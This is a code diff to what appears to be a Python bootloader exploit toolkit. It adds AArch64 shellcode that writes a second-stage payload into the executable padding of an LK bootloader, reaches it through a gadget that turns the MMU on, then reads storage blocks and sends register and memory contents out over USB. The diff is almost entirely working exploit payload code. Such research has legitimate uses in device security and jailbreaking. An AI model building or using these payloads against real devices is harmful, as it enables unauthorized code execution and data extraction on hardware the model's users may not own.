@@ -398,8 +398,18 @@ def smp_marker_wrapper(marker_addr=0xF4F00400, value=0x1337C0DE):
     mrs x11, currentel
     str x11, [x9, #0x18]
     ldr w0, [x0, #0x28]
-    ret
     """
+
+
+# PACIBSP / AUTIBSP raw encodings (keystone has no mnemonic for them).
+PACIBSP = bytes.fromhex("7f2303d5")
+AUTIBSP = bytes.fromhex("ff2303d5")
+RET = bytes.fromhex("c0035fd6")
+
+
+def smp_marker_wrapper_code(marker_addr=0xF4F00400, value=0x1337C0DE):
+    """Full hook code: PAC/BTI-compatible prologue and epilogue around the body."""
+    return PACIBSP + asm(smp_marker_wrapper(marker_addr, value)) + AUTIBSP + RET
 
 
 def slot_names():
@@ -572,6 +582,173 @@ scan_done_{idx}:
 spin:
     b spin
 """
+
+
+# Text padding in the executable LK region: 0xf493c980..0xf493d000 is 0x680
+# zero bytes with no static references, and the MMU maps 0xf4800000..0xf4944c28
+# as EL1 RO+X.  A reply-context payload (MMU off) can write it physically.
+TEXT_STAGE2_ADDR = 0xF493C980
+
+BTI_JC = bytes.fromhex("df2403d5")  # bti jc (hint NOP when BTI is off)
+
+
+def stage2_block_probe(buf=0xC5400000, dev=0, start=0x14000, count=0x200,
+                       tx_fn=0xF480FE9C, blk_bread=0xF4847BA0):
+    """Code that runs from LK text with the MMU ON (after stage-2 switch).
+
+    Sends 4 diagnostic frames over the LK USB TX function:
+      "S2ALIVE!", SCTLR_EL1, TTBR0_EL1, TCR_EL1
+    then calls blk_bread(buf, dev, start, count), invalidates the buffer's
+    cache lines, and sends 5 more frames:
+      status (u64), buf[0:8], buf[8:16], buf[16:24], buf[24:32]
+    Finally spins.
+    """
+    return BTI_JC + asm(f"""
+    movz x9, #0xfe00
+    movk x9, #0xe00f, lsl #16
+    mov sp, x9
+    mrs x19, sctlr_el1
+    str x19, [sp, #0x08]
+    mrs x19, ttbr0_el1
+    str x19, [sp, #0x10]
+    mrs x19, tcr_el1
+    str x19, [sp, #0x18]
+    movz x19, #0x3253
+    movk x19, #0x4c41, lsl #16
+    movk x19, #0x5649, lsl #32
+    movk x19, #0x2145, lsl #48
+    str x19, [sp, #0x00]
+    mov x20, sp
+    add x21, sp, #0x40
+clean1:
+    dc civac, x20
+    add x20, x20, #0x40
+    cmp x20, x21
+    b.lo clean1
+    dsb sy
+    mov x22, sp
+    mov w23, #4
+    bl send_frames
+    movz x19, #{(buf) & 0xffff:#x}
+    movk x19, #{(buf >> 16) & 0xffff:#x}, lsl #16
+    movz x10, #0xdead
+    movk x10, #0xbeef, lsl #16
+    str x10, [x19]
+    str x10, [x19, #8]
+    str x10, [x19, #0x10]
+    str x10, [x19, #0x18]
+    mov x20, x19
+    add x21, x19, #0x40
+clean2:
+    dc civac, x20
+    add x20, x20, #0x40
+    cmp x20, x21
+    b.lo clean2
+    dsb sy
+    mov x0, x19
+    mov w1, #{dev}
+    movz x2, #{start & 0xffff:#x}
+    movk x2, #{(start >> 16) & 0xffff:#x}, lsl #16
+    mov w3, #{count}
+    movz x9, #{blk_bread & 0xffff:#x}
+    movk x9, #{(blk_bread >> 16) & 0xffff:#x}, lsl #16
+    blr x9
+    mov w19, w0
+    movz x20, #{(buf) & 0xffff:#x}
+    movk x20, #{(buf >> 16) & 0xffff:#x}, lsl #16
+    add x21, x20, #0x40
+inval:
+    dc ivac, x20
+    add x20, x20, #0x40
+    cmp x20, x21
+    b.lo inval
+    dsb sy
+    str w19, [sp, #0x20]
+    str wzr, [sp, #0x24]
+    movz x20, #{(buf) & 0xffff:#x}
+    movk x20, #{(buf >> 16) & 0xffff:#x}, lsl #16
+    ldr x10, [x20]
+    str x10, [sp, #0x28]
+    ldr x10, [x20, #8]
+    str x10, [sp, #0x30]
+    ldr x10, [x20, #0x10]
+    str x10, [sp, #0x38]
+    ldr x10, [x20, #0x18]
+    str x10, [sp, #0x40]
+    add x20, sp, #0x20
+    dc civac, x20
+    add x20, sp, #0x40
+    dc civac, x20
+    dsb sy
+    add x22, sp, #0x20
+    mov w23, #5
+    bl send_frames
+spin:
+    b spin
+send_frames:
+    stp x29, x30, [sp, #-0x10]!
+    mov x29, sp
+sf_loop:
+    mov x0, x22
+    mov w1, #8
+    movz x9, #{tx_fn & 0xffff:#x}
+    movk x9, #{(tx_fn >> 16) & 0xffff:#x}, lsl #16
+    blr x9
+    add x22, x22, #8
+    subs w23, w23, #1
+    b.ne sf_loop
+    ldp x29, x30, [sp], #0x10
+    ret
+    """)
+
+
+def text_stage_payload(stage2, dest=TEXT_STAGE2_ADDR, payload_base=0xC5000000,
+                       blob_off=0x400):
+    """MMU-off reply payload: copy `stage2` into LK text, clean caches, enable
+    the MMU via the MMU_ENABLE gadget (0xf481db4c) and jump to the stage-2.
+
+    The stage-2 blob is embedded at `payload_base + blob_off`.
+    """
+    src = payload_base + blob_off
+    n = len(stage2)
+    align = (n + 0x3F) & ~0x3F
+    code = asm(f"""
+    movz x19, #{src & 0xffff:#x}
+    movk x19, #{(src >> 16) & 0xffff:#x}, lsl #16
+    movz x20, #{dest & 0xffff:#x}
+    movk x20, #{(dest >> 16) & 0xffff:#x}, lsl #16
+    mov w21, #{n}
+copy_loop:
+    ldrb w22, [x19], #1
+    strb w22, [x20], #1
+    subs w21, w21, #1
+    b.ne copy_loop
+    movz x20, #{dest & 0xffff:#x}
+    movk x20, #{(dest >> 16) & 0xffff:#x}, lsl #16
+    add x23, x20, #{align:#x}
+clean_loop:
+    dc civac, x20
+    add x20, x20, #0x40
+    cmp x20, x23
+    b.lo clean_loop
+    dsb sy
+    ic ialluis
+    dsb ish
+    isb
+    tlbi vmalle1is
+    dsb ish
+    isb
+    movz x30, #{dest & 0xffff:#x}
+    movk x30, #{(dest >> 16) & 0xffff:#x}, lsl #16
+    movz x9, #0xdb4c
+    movk x9, #0xf481, lsl #16
+    br x9
+spin:
+    b spin
+    """)
+    if len(code) > blob_off:
+        raise ValueError("writer code overlaps the embedded stage-2 blob")
+    return code + bytes(blob_off - len(code)) + stage2
 
 
 if __name__ == "__main__":
